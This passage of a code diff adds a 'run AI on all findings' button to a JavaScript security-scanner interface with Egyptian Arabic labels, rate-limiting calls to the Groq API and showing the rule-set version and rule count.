+    try { await runAi(f); } catch (err) { /* الرسالة ظاهرة جنب الزرار */ }
+  });
+  $('aiAll').addEventListener('click', async () => {
+    if (AI.running) { AI.running = false; return; }
+    AI.running = true;
+    const list = aiCandidates().sort((x, y) => K.SEV[x.sev].rank - K.SEV[y.sev].rank).slice(0, 30);
+    let n = 0;
+    for (const f of list) {
+      if (!AI.running) break;
+      $('aiAll').textContent = `Groq شغال ${++n}/${list.length} — دوس للإيقاف`;
+      try { await runAi(f); } catch (err) { $('aiAll').textContent = err.message; AI.running = false; setTimeout(updateDock, 4000); return; }
+      await new Promise(r => setTimeout(r, 2500)); // حد Groq المجاني
+    }
+    AI.running = false; updateDock();
+  });
+
   /* ---------- التصدير ---------- */
   function markdown() {
     const F = S.findings;
@@ -1799,6 +2297,7 @@ if (typeof module !== 'undefined') module.exports = Kashef;
   });
 
   /* ---------- البداية ---------- */
+  $('ver').textContent = `RADAR · قواعد نسخة ${K.VERSION} · ${K.RULES.length + K.FILE_RULES.length} قاعدة · بتتحدّث كل أسبوع`;
   const saved = store.get('radar.t');
   if (saved) {
     $('gateBtn').disabled = true; $('gateBtn').textContent = 'بنتأكد من التوكن…';
